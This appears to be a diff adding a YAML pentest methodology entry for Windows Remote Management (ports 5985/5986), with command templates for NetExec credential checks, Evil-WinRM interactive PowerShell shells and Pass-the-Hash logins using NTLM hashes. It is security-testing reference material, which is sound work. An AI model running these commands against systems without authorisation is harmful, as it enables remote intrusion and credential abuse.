@@ -1,0 +1,50 @@
+id: winrm
+title: Windows Remote Management (WinRM - Port 5985 / 5986)
+category: network
+description: Methodology for WinRM management on ports 5985 (HTTP) and 5986 (HTTPS). Covers authentication probes, Evil-WinRM interactive shells, Pass-the-Hash, and PowerShell script loading.
+triggers:
+  ports:
+    - 5985
+    - 5986
+tags:
+  - winrm
+  - evil-winrm
+  - windows
+  - remote-shell
+techniques:
+  - id: winrm-auth-check
+    title: WinRM Authentication & Access Check (NetExec)
+    phase: reconnaissance
+    purpose: Validate WinRM credentials and verify if the user belongs to Remote Management Users or Local Administrators.
+    commands:
+      - cmd: netexec winrm {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'
+    expectedOutput:
+      - '[+] WINRM {{TARGET}}:5985 (name:WIN-SERVER) (Pwn3d!)'
+    commonMistakes:
+      - Assuming WinRM is only for Administrators; users in `Remote Management Users` group can also log in.
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/5985-5986-pentesting-winrm
+  - id: winrm-evil-shell
+    title: Interactive PowerShell Shell (Evil-WinRM)
+    phase: exploitation
+    purpose: Spawn a high-performance interactive PowerShell terminal with built-in script loading, file transfers, and in-memory execution.
+    commands:
+      - cmd: evil-winrm -i {{TARGET}} -u '{{USERNAME}}' -p '{{PASSWORD}}'
+    expectedOutput:
+      - '*Evil-WinRM* PS C:\Users\{{USERNAME}}\Documents>'
+    commonMistakes:
+      - Not testing Pass-the-Hash with `-H {{HASH}}` if only NTLM hash is known.
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/5985-5986-pentesting-winrm
+  - id: winrm-pth-shell
+    title: Pass-the-Hash WinRM Login
+    phase: exploitation
+    purpose: Authenticate over WinRM using an extracted 32-character NTLM password hash without cracking it.
+    commands:
+      - cmd: evil-winrm -i {{TARGET}} -u '{{USERNAME|Administrator}}' -H '{{HASH}}'
+    expectedOutput:
+      - '*Evil-WinRM* PS C:\Users\Administrator\Documents>'
+    commonMistakes:
+      - Supplying the full `LM:NTLM` string; Evil-WinRM requires only the 32-character NTLM hash part.
+    references:
+      - https://book.hacktricks.xyz/network-services-pentesting/5985-5986-pentesting-winrm
